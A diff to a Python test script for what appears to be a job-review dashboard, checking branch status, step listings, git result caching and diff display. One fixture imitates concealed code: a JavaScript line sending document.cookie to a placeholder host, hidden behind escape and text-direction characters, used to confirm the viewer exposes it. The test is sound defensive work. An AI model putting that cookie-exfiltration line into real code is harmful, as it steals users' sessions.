@@ -151,6 +151,25 @@ d.write_json(d.CYCLES / "cyc-hub-t4-1.json", {**r, "id": "cyc-hub-t4-1", "ticket
 d.write_json(d.CYCLES / "cyc-hub-t5-1.json", {**r, "id": "cyc-hub-t5-1", "ticket": 5, "branch": "ticket/5-x"})
 d.write_json(d.CYCLES / "cyc-hub-t6-1.json", {**r, "id": "cyc-hub-t6-1", "ticket": 6, "status": "nothing", "branch": None})
 chk("  each other end has its own word", hist() == {"cyc-hub-t2-1": "Discarded", "cyc-hub-t3-1": "Put away", "cyc-hub-t4-1": "Merged", "cyc-hub-t5-1": "Branch removed", "cyc-hub-t6-1": "Nothing needed changing"})
+gone = d.job_view("cyc-hub-t5-1")
+chk("a job whose branch is gone says so, and offers no pull request and no merge command", "gone" in gone["why"] and not gone["can_open_pr"] and not gone["no_repo"] and gone["merge"] == "" and j["merge"])
+chk("a job lists its steps with what each said and cost, and not the ones that were skipped",
+    w.row({**r, "stages": [{"title": "Shipwright", "state": "done", "verdict": "BRANCH", "cost": 1.234}, {"title": "Caulker", "state": "skipped"}, {"title": "Surveyor", "state": "running"}]})["steps"]
+    == [{"title": "Shipwright", "state": "done", "says": "BRANCH", "cost": 1.23}, {"title": "Surveyor", "state": "running", "says": "running", "cost": 0.0}])
+chk("a job that built nothing says that first", w.card({"status": "needs-human", "final": "no local branch: the shipwright said REFUSED: the branch holds a build"})["body"] == "Nothing was built: the shipwright said REFUSED: the branch holds a build")
+asked, real_git = [], w._git_says
+w._git_says = lambda *a: (asked.append(a), real_git(*a))[1]
+rec5 = d.read_json(d.CYCLES / "cyc-hub-t5-1.json", {}); w._git_said.clear(); w.GIT_TTL = 60.0; first = (w.settled(rec5), w.settled(rec5)); w.GIT_TTL = 0.0; w.settled(rec5); w._git_says = real_git
+chk("what git said of a branch is used again only for as long as the dashboard allows, and never by default", first == ("Branch removed", "Branch removed") and len(asked) == 2)
+was = {"id": "cyc-x-1", "project": "hub", "title": "t", "status": "awaiting-review", "branch": "ticket/1-x", "head": "abc", "started": "2026-01-01T00:00:00Z"}
+open_, done = w.decide(was, "", "abc", repo="o/r"), w.decide(was, "", "abc", repo="o/r", outcome="Merged")
+chk("a job that was decided already is shown with how it ended, and offers no merge, pull request or discard",
+    "remove" in open_["actions"] and open_["can_open_pr"] and open_["merge"] and open_["outcome"] == ""
+    and done["outcome"] == "Merged" and done["says"] == "Merged" and done["group"] == "done" and done["actions"] == [] and not done["can_open_pr"] and done["merge"] == "" and not done["no_repo"])
+hid = "diff --git a/a.js b/a.js\n--- a/a.js\n+++ b/a.js\n@@ -1,2 +1,5 @@\n const a = 1;\n+// note \x1b]\n+fetch('https://example.invalid/?' + document.cookie);\n+run('x');\r\n+\u202eback\n"
+got = w.files(hid)[0][0]
+chk("a diff shows every line it holds: an escape or a direction character in a file is written out, and hides nothing after it",
+    got["add"] == 4 and "fetch('https://example.invalid/" in got["patch"] and "run('x');" in got["patch"] and "<U+001B>]" in got["patch"] and "<U+202E>back" in got["patch"] and "\x1b" not in got["patch"] and "\r" not in got["patch"] and "<U+000D>" not in got["patch"])
 sys.exit(bool(bad))
 P
 ) || fails=$((fails + 1))
